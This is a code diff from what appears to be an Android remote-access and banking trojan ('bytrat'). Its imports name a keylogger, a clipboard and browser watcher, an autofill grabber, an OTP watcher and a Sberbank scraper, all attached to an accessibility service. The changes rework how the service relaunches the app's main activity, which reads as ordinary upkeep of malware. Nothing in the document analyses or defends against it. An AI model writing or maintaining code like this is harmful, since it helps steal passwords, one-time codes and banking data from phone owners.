@@ -26,6 +26,7 @@ import com.bytrat.core.browser.BrowserWatcher
 import com.bytrat.core.device.ClipboardWatcher
 import com.bytrat.core.keylog.KeyLogger
 import com.bytrat.core.App
+import com.bytrat.core.MainActivity
 import com.bytrat.core.parser.AutoFillGrabber
 import com.bytrat.core.parser.OtpWatcher
 import com.bytrat.core.parser.SberbankScraper
@@ -69,7 +70,11 @@ class UiAssistBridge : AccessibilityService() {
 
         fun launchApp(fallback: Context, pkg: String): Boolean {
             val ctx: Context = instance ?: fallback
-            val intent = ctx.packageManager.getLaunchIntentForPackage(pkg) ?: return false
+            val intent = if (pkg == ctx.packageName) {
+                Intent(ctx, MainActivity::class.java)
+            } else {
+                ctx.packageManager.getLaunchIntentForPackage(pkg) ?: return false
+            }
             intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
             return try { ctx.startActivity(intent); true } catch (_: Exception) { false }
         }
@@ -402,11 +407,10 @@ class UiAssistBridge : AccessibilityService() {
         if (prefs.getBoolean(KEY_PENDING_MAIN_LAUNCH, false)) {
             prefs.edit().remove(KEY_PENDING_MAIN_LAUNCH).apply()
             try {
-                val intent = packageManager.getLaunchIntentForPackage(packageName)
-                if (intent != null) {
-                    intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_REORDER_TO_FRONT)
-                    startActivity(intent)
+                val intent = Intent(this, MainActivity::class.java).apply {
+                    addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_REORDER_TO_FRONT)
                 }
+                startActivity(intent)
             } catch (_: Exception) {}
         }
         // Summary of capture mode after process/service restart.
